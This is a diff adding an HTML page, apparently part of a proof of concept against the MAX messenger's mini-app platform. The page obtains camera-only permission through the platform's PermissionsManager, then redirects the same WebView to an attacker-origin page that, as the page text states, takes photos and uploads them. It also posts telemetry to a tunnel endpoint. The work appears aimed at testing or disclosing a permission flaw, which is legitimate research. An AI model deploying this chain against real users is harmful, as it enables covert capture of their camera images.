@@ -1,0 +1,156 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>MAX test — страница бота (ТОЛЬКО КАМЕРА, origin A)</title>
+  <script src="https://st.max.ru/js/max-web-app.js"></script>
+  <style>
+    body { font-family: system-ui, -apple-system, Segoe UI, Roboto, sans-serif; padding: 16px; line-height: 1.35; }
+    h1 { font-size: 19px; margin: 0 0 12px; }
+    code { background: #f1f1f1; padding: 1px 4px; border-radius: 4px; word-break: break-all; }
+    .card { border: 1px solid #ddd; border-radius: 10px; padding: 12px; margin: 12px 0; }
+    .warn { background: #fff3cd; border: 1px solid #ffd966; border-radius: 8px; padding: 10px; margin: 10px 0; }
+    .ok { color: #116b2f; font-weight: 700; }
+    .err { color: #a40000; font-weight: 700; }
+    button { display: block; width: 100%; padding: 12px; margin: 10px 0; font-size: 15px; border-radius: 10px; border: 0; background: #2b6cff; color: #fff; font-weight: 600; }
+    button.secondary { background: #4b5563; }
+    button:disabled { opacity: .5; }
+    pre { background: #f7f7f7; border-radius: 8px; padding: 10px; white-space: pre-wrap; word-break: break-word; font-size: 12px; }
+    .muted { color: #666; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <h1>Страница бота — origin A (ТОЛЬКО КАМЕРА)</h1>
+  <p>Origin A: <code id="origin">?</code></p>
+  <p>Origin B (захват камеры): <code id="attackerOrigin">?</code></p>
+  <div id="originWarning" class="warn" hidden>
+    ВНИМАНИЕ: origin A и origin B совпадают (или URL страницы B не настроен).
+  </div>
+
+  <div class="card">
+    <div>WebApp: <b id="webappStatus">проверка...</b></div>
+    <div>query_id в WebAppData: <b id="queryIdStatus">проверка...</b></div>
+    <div>WebViewHandler: <b id="wvhStatus">проверка...</b></div>
+    <div>Platform: <b id="platform">-</b></div>
+  </div>
+
+  <p class="muted">Сначала выдайте боту разрешение ТОЛЬКО на камеру. Подтвердите в MAX и Android.</p>
+  <button id="grantBtn">1. Запросить ТОЛЬКО камеру</button>
+  <pre id="grantStatus">Разрешение ещё не запрашивалось.</pre>
+
+  <button id="goBtn" class="secondary">2. Перейти на страницу захвата камеры (origin B)</button>
+  <p class="muted">Страница B откроется в том же WebView. Она не подключает MAX Bridge и не знает query_id: просто вызовет getUserMedia({video:true}), сделает 2 фото и отправит их на сервер проверки.</p>
+
+  <pre id="log"></pre>
+
+  <script>
+    // ================= НАСТРОЙКА =================
+    // Абсолютный HTTPS-URL страницы camera_attacker_page.html на ДРУГОМ origin.
+    // После публикации сюда подставляется htmlpreview-URL с pinned commit.
+    const ATTACKER_URL =
+      new URLSearchParams(location.search).get("attacker") ||
+      "https://htmlpreview.github.io/?https://raw.githubusercontent.com/mishakfkf-rgb/max-camera-poc/REPLACE_COMMIT/camera_attacker_page.html";
+    // =============================================
+
+    const $ = (id) => document.getElementById(id);
+    const origin = location.origin;
+
+    const LOG_URL = "https://gorgeous-noticed-knit-housewares.trycloudflare.com/log";
+    function sendLog(event, data) {
+      const payload = JSON.stringify(Object.assign({ page: "A-camera", event: event, t: Date.now(), origin: origin }, data || {}));
+      try { console.log("[LOG]", payload); } catch (_) {}
+      try {
+        fetch(LOG_URL, {
+          method: "POST",
+          headers: { "Content-Type": "text/plain" },
+          body: payload,
+          keepalive: true
+        }).catch(function () {});
+      } catch (_) {}
+    }
+
+    $('origin').textContent = origin;
+
+    let attackerOrigin = '(некорректный URL)';
+    try { attackerOrigin = new URL(ATTACKER_URL).origin; } catch (_) {}
+    $('attackerOrigin').textContent = attackerOrigin;
+
+    const placeholder = ATTACKER_URL.includes('REPLACE_COMMIT');
+    if (placeholder || attackerOrigin === origin) {
+      $('originWarning').hidden = false;
+    }
+
+    function log(s) {
+      $('log').textContent += '[' + new Date().toLocaleTimeString() + '] ' + s + '\n';
+    }
+
+    function setWebAppStatus() {
+      const wa = window.WebApp;
+      $('webappStatus').textContent = wa ? 'есть' : 'НЕТ (страница открыта не в mini-app?)';
+      $('wvhStatus').textContent = window.WebViewHandler ? 'есть' : 'НЕТ';
+      $('wvhStatus').className = window.WebViewHandler ? 'ok' : 'err';
+      if (!wa) {
+        sendLog('A_load', { hasWebApp: false, hasWebViewHandler: !!window.WebViewHandler, hasQueryId: false });
+        return;
+      }
+      $('platform').textContent = wa.platform || '(нет)';
+      const qid = wa.initDataUnsafe && wa.initDataUnsafe.query_id;
+      $('queryIdStatus').textContent = qid ? 'есть' : 'НЕТ';
+      $('queryIdStatus').className = qid ? 'ok' : 'err';
+      log('WebApp есть; platform=' + (wa.platform || '?') + ', hasQueryId=' + !!qid);
+      sendLog('A_load', {
+        hasWebApp: true,
+        hasPermissionsManager: !!wa.PermissionsManager,
+        hasQueryId: !!qid,
+        hasWebViewHandler: !!window.WebViewHandler,
+        platform: wa.platform || null
+      });
+    }
+    setTimeout(setWebAppStatus, 50);
+
+    $('goBtn').onclick = () => {
+      if (placeholder || attackerOrigin === origin) {
+        alert('Сначала укажите в camera_bot_page.html URL страницы B на другом origin (ATTACKER_URL).');
+        return;
+      }
+      log('Переход на ' + ATTACKER_URL);
+      sendLog('A_go', { attackerUrl: ATTACKER_URL, attackerOrigin: attackerOrigin });
+      setTimeout(function () { location.href = ATTACKER_URL; }, 450);
+    };
+
+    $('grantBtn').onclick = async () => {
+      const btn = $('grantBtn');
+      const wa = window.WebApp;
+      sendLog('A_grant_click');
+      if (!wa || !wa.PermissionsManager) {
+        $('grantStatus').textContent = 'ОШИБКА: window.WebApp.PermissionsManager недоступен. Откройте страницу как мини-приложение MAX.';
+        sendLog('A_no_permissions_manager', { hasWebApp: !!wa });
+        return;
+      }
+      btn.disabled = true;
+      let stage = 'init';
+      $('grantStatus').textContent = 'Инициализация PermissionsManager...';
+      try {
+        const initInfo = await wa.PermissionsManager.init();
+        log('init: ' + JSON.stringify(initInfo));
+        sendLog('A_init_ok', { info: initInfo });
+        $('grantStatus').textContent = 'Запрос доступа к камере, подтвердите в MAX и Android...\n' + JSON.stringify(initInfo, null, 2);
+        stage = 'request';
+        const info = await wa.PermissionsManager.requestAccess(['camera'], 'Тест камеры (camera-only PoC)');
+        log('requestAccess OK (camera): ' + JSON.stringify(info));
+        sendLog('A_request_ok', { info: info });
+        $('grantStatus').textContent = 'РЕЗУЛЬТАТ requestAccess (camera):\n' + JSON.stringify(info, null, 2);
+      } catch (e) {
+        const err = (e && e.error) ? e.error : e;
+        log('requestAccess ERROR (camera): ' + JSON.stringify(err));
+        sendLog('A_' + stage + '_err', { error: err });
+        $('grantStatus').textContent = 'ОШИБКА requestAccess (camera):\n' + JSON.stringify(err, null, 2) +
+          '\n\nЕсли код not_inited/refused — возможно, на этом аккаунте/устройстве выключен флаг webapp-video-stream или страница открыта не как mini-app.';
+      } finally {
+        btn.disabled = false;
+      }
+    };
+  </script>
+</body>
+</html>
